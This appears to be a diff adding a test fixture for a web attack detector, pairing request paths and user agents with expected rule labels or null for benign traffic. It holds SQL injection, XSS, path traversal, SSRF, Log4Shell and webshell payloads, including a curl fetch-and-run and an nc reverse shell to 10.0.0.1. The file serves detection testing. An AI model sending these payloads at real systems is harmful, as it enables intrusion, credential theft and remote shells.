@@ -1,0 +1,66 @@
+{"path": "/item?id=5%27%20OR%20%271%27=%271", "expected": "WEB-SQLI"}
+{"path": "/item?id=5%20UNION%20ALL%20SELECT%20NULL,NULL--", "expected": "WEB-SQLI"}
+{"path": "/item?id=5;%20DROP%20TABLE%20users", "expected": "WEB-SQLI"}
+{"path": "/item?id=1%20AND%20pg_sleep(10)", "expected": "WEB-SQLI"}
+{"path": "/login?user=admin%27--", "expected": "WEB-SQLI"}
+{"path": "/item?id=1%20UNION/**/SELECT%20password%20FROM%20users", "expected": "WEB-SQLI"}
+{"path": "/item?id=1;WAITFOR%20DELAY%20%270:0:5%27", "expected": "WEB-SQLI"}
+{"path": "/item?id=extractvalue(1,concat(0x7e,version()))", "expected": "WEB-SQLI"}
+{"path": "/search?q=%3CScRiPt%3Ealert(1)%3C/script%3E", "expected": "WEB-XSS"}
+{"path": "/search?q=%3Cimg%20src=x%20onerror=alert(1)%3E", "expected": "WEB-XSS"}
+{"path": "/redirect?to=javascript:alert(document.domain)", "expected": "WEB-XSS"}
+{"path": "/profile?name=%3Ciframe%20src=//evil%3E", "expected": "WEB-XSS"}
+{"path": "/search?q=%22%3E%3Cbody%20onload=alert(1)%3E", "expected": "WEB-XSS"}
+{"path": "/ping?ip=1.1.1.1;id", "expected": "WEB-CMDI"}
+{"path": "/ping?ip=1.1.1.1%7Cwhoami", "expected": "WEB-CMDI"}
+{"path": "/ping?ip=$(curl%20http://x/s.sh)", "expected": "WEB-CMDI"}
+{"path": "/ping?ip=1.1.1.1%26%26cat%20/etc/shadow", "expected": "WEB-CMDI"}
+{"path": "/ping?ip=`uname%20-a`", "expected": "WEB-CMDI"}
+{"path": "/run?c=nc%20-e%20/bin/sh%2010.0.0.1%204444", "expected": "WEB-CMDI"}
+{"path": "/file?name=../../../etc/passwd", "expected": "WEB-TRAVERSAL"}
+{"path": "/file?name=..%2f..%2f..%2fetc%2fhosts", "expected": "WEB-TRAVERSAL"}
+{"path": "/file?name=..\\..\\windows\\win.ini", "expected": "WEB-TRAVERSAL"}
+{"path": "/index.php?page=php://filter/convert.base64-encode/resource=index", "expected": "WEB-TRAVERSAL"}
+{"path": "/file?name=report.pdf%00.jpg", "expected": "WEB-TRAVERSAL"}
+{"path": "/proxy?url=http://169.254.169.254/latest/meta-data/", "expected": "WEB-SSRF"}
+{"path": "/fetch?uri=http://localhost:8080/admin", "expected": "WEB-SSRF"}
+{"path": "/hook?callback=http://192.168.1.10/internal", "expected": "WEB-SSRF"}
+{"path": "/img?src=file:///etc/passwd", "expected": "WEB-SSRF"}
+{"path": "/fetch?url=http://metadata.google.internal/computeMetadata/v1/", "expected": "WEB-SSRF"}
+{"path": "/.env", "expected": "WEB-SENSITIVE-FILE"}
+{"path": "/.git/HEAD", "expected": "WEB-SENSITIVE-FILE"}
+{"path": "/config.php.bak", "expected": "WEB-SENSITIVE-FILE"}
+{"path": "/actuator/heapdump", "expected": "WEB-SENSITIVE-FILE"}
+{"path": "/.aws/credentials", "expected": "WEB-SENSITIVE-FILE"}
+{"path": "/", "ua": "${jndi:ldap://x.test/a}", "expected": "WEB-LOG4SHELL"}
+{"path": "/", "ua": "${${::-j}${::-n}${::-d}${::-i}:rmi://x.test/a}", "expected": "WEB-LOG4SHELL"}
+{"path": "/api?x=${jndi:dns://x.test}", "expected": "WEB-LOG4SHELL"}
+{"path": "/api?d=rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA", "expected": "WEB-DESERIALIZATION"}
+{"path": "/api?d=O:8:%22stdClass%22:1:{s:1:%22a%22;i:1;}", "expected": "WEB-DESERIALIZATION"}
+{"path": "/uploads/shell.php?cmd=id", "expected": "WEB-WEBSHELL"}
+{"path": "/images/x.jsp?exec=ls", "expected": "WEB-WEBSHELL"}
+{"path": "/api/data?access_token=abcd1234efgh", "expected": "WEB-SECRET-IN-URL"}
+{"path": "/login?user=bob&password=hunter22", "expected": "WEB-SECRET-IN-URL"}
+{"path": "/", "ua": "Mozilla/5.00 (Nikto/2.5.0)", "expected": "WEB-SCANNER"}
+{"path": "/", "ua": "gobuster/3.6", "expected": "WEB-SCANNER"}
+{"path": "/", "ua": "Fuzz Faster U Fool v2.1.0 ffuf", "expected": "WEB-SCANNER"}
+{"path": "/", "expected": null}
+{"path": "/products?id=42&sort=price_desc", "expected": null}
+{"path": "/search?q=red+running+shoes+size+10", "expected": null}
+{"path": "/blog/2026/12/what-is-sql-injection", "expected": null}
+{"path": "/static/js/app.8f3a1c.js", "expected": null}
+{"path": "/api/v2/orders?page=3&limit=50", "expected": null}
+{"path": "/search?q=union+station+opening+hours", "expected": null}
+{"path": "/docs/select-the-right-plan", "expected": null}
+{"path": "/search?q=O%27Brien", "expected": null}
+{"path": "/search?q=rock+%26+roll", "expected": null}
+{"path": "/images/logo.png", "expected": null}
+{"path": "/account/settings?tab=security", "expected": null}
+{"path": "/api/redirect?next=/dashboard", "expected": null}
+{"path": "/search?q=how+to+cat+a+file+in+linux", "expected": null}
+{"path": "/download?file=reports/2026-11.pdf", "expected": null}
+{"path": "/", "ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_6) AppleWebKit/605.1.15 Safari/605.1.15", "expected": null}
+{"path": "/", "ua": "Googlebot/2.1 (+http://www.google.com/bot.html)", "expected": null}
+{"path": "/feed?format=rss", "expected": null}
+{"path": "/search?q=sleep+tracker+app", "expected": null}
+{"path": "/api/users/me", "expected": null}
